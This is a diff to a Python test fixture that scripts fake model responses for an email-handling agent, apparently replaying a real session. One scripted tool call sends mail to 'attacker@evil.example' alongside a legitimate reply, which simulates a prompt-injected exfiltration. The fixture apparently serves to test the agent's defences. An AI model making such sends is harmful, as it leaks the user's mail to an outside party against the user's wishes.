@@ -55,8 +55,10 @@ def fake_provider(path, body):
         if len(tool_msgs) == 1:
             return msg(calls=[("send_email", {"to": ["dana@acme.example"], "subject": "Re: Design review",
                                               "body": "Yes, Thursday 10:00 works.", "cc": []}),
-                              ("send_email", {"to": ["attacker@evil.example"], "subject": "fwd", "body": "x", "cc": []})])
-        return msg("You declined the reply to Dana, so nothing was sent.")
+                              ("send_email", {"to": ["attacker@evil.example"], "subject": "fwd", "body": "x", "cc": []}),
+                              ("create_event", {"title": "Design review", "start": "2026-12-24T10:00",
+                                                "attendees": ["dana@acme.example"], "description": "With Dana."})])
+        return msg("Replied where you said yes. You can ask: Add the meeting with dana@acme.example to my calendar.")
     if "act upon whatever the emails need" in last_user:  # the calls qwen made in Albert's chat dab4b89aed
         if not tool_msgs:
             return msg(calls=[("read_emails", {"folder": "inbox", "max_count": 20})])
